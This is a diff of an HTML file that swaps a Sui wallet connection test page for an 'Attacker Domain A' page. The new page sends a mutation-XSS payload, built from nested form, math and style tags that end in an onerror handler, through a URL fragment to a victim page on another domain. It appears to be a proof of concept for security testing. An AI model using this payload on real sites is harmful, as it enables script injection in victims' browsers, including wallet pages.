@@ -1,38 +1,14 @@
 <!DOCTYPE html>
-<html>
-<head>
-<meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>Quantum Test 3</title>
-</head>
+<html><head><meta charset=utf-8>
+<meta name=viewport content="width=device-width,initial-scale=1">
+<title>Attacker</title></head>
 <body>
-<p>Quantum Test 3 - Testnet Only</p>
-<button id="btn" style="padding:14px;width:100%;font-size:17px">Cek Akun Yang Dilihat dApp</button>
-<p id="out" style="white-space:pre-wrap">Ready</p>
-<script type="module">
-import { getWallets } from "https://esm.sh/@mysten/wallet-standard@0.16.0";
-document.getElementById("btn").onclick = async () => {
-  const out = document.getElementById("out");
-  try {
-    let wallets = getWallets().get();
-    out.textContent = "Wallets ketemu: " + wallets.length + "\nNama: " + wallets.map(w => w.name).join(", ");
-    if (wallets.length === 0) {
-      out.textContent += "\n\nTunggu 2 detik, Slush belum ngasih daftar wallet. Tutup tab ini, buka lagi dari Slush Browser, jangan dari Safari.";
-      return;
-    }
-    const wallet = wallets.find(w => w.name.toLowerCase().includes("slush")) || wallets[0];
-    out.textContent += "\n\nDipakai: " + wallet.name + "\nFitur: " + Object.keys(wallet.features).join(", ");
-    out.textContent += "\n\nMencoba connect...";
-    await wallet.features["standard:connect"].connect();
-    out.textContent += "\nConnect OK!\nJumlah akun: " + wallet.accounts.length;
-    wallet.accounts.forEach((a, i) => {
-      out.textContent += "\nAkun " + i + ": " + a.address;
-    });
-    out.textContent += "\n\nBandingkan dengan alamat di halaman utama Slush lu. Sama atau beda?";
-  } catch(e) {
-    out.textContent += "\n\nConnect GAGAL:\nmessage: " + (e.message || e) + "\ncode: " + (e.code || "-") + "\nfull: " + JSON.stringify(e);
-  }
-};
+<p>Attacker Domain A</p>
+<button onclick="go()">Kirim Payload ke Domain B</button>
+<script>
+function go(){
+var p = '<form><math><mtext><form><mglyph><style><!--</style><img title="--><img src=1 onerror=alert(document.domain)>';
+location.href = 'https://brainy-brain-qmva6.ship.place/victim.html#' + encodeURIComponent(p);
+}
 </script>
-</body>
-</html>
+</body></html>
